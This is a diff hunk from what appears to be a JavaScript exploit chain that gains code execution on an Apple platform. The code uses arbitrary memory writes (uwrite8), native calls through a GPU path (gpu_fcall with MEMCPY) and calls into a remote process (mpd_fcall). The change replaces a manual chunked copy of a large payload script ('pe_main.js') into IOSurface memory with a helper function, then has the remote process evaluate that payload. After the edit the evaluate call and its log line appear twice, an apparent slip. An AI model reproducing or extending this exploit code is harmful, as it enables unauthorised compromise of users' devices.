@@ -8052,32 +8052,17 @@
     // Expose surface_address to evaluated scripts
     globalThis.__sa = surface_address;
 
-    // Convert pe_main.js — NO preprocessing, original code
+    // Convert pe_main.js — use mpd_create_cfstring like original code
     let full_code = getJS('pe_main.js').replace(/[^\x00-\x7f]/g, function(c) { if (c === '—') return '--'; return '?'; });
-    LOG(`[MPD] pe_main.js original: ${full_code.length} chars (${(full_code.length/1024).toFixed(0)}KB)`);
-    // NO strip_iife, NO comment removal — evaluate original 778KB code
+    LOG(`[MPD] pe_main.js: ${full_code.length} chars (${(full_code.length/1024).toFixed(0)}KB)`);
 
-    // Write to IOSurface and create CFString
-    let eval_base = 0x40000n;
-    let chunk_size = 0x40000n;
-    let te = new TextEncoder();
-    let code_bytes = te.encode(full_code);
-    let code_len = BigInt(code_bytes.length);
-    let code_offset = eval_base;
-    let write_offset = 0;
-    while (write_offset < code_bytes.length) {
-      let sz = BigInt(Math.min(code_bytes.length - write_offset, Number(chunk_size)));
-      for (let i = 0; i < Number(sz); i++) fast_scratchpad_u8[i] = code_bytes[write_offset + i];
-      gpu_fcall(MEMCPY, surface_address + code_offset + BigInt(write_offset), fast_scratchpad, sz);
-      write_offset += Number(sz);
-    }
-    uwrite8(surface_address + code_offset + code_len, 0n);
-    let remote = surface_address_remote + code_offset;
-    let cfstr = mpd_fcall(CFSTRINGCREATEWITHBYTES, kCFAllocatorDefault, remote, code_len, kCFStringEncodingUTF8, 0n);
-    LOG(`[MPD] CFString: ${cfstr.hex()} len=${code_len}`);
-    // Reset fcall mechanism before nowait_exit
-    setup_nativefcall_fcall();
-    LOG("[MPD] fcall reinit done, firing nowait_exit...");
+    // Create CFString using original method (CFStringCreateWithCString via mpd_create_cfstring)
+    let cfstr = mpd_create_cfstring(full_code);
+    LOG(`[MPD] CFString via mpd_create_cfstring: ${cfstr.hex()}`);
+
+    // Fire-and-forget: use nowait_exit like the original code
+    mpd_evaluateScript_nowait_exit(ctx, cfstr);
+    LOG("[MPD] pe_main evaluateScript fired (original method)");
     // Fire-and-forget: use nowait_exit like the original code
     mpd_evaluateScript_nowait_exit(ctx, cfstr);
     LOG("[MPD] pe_main evaluateScript fired (nowait_exit)");
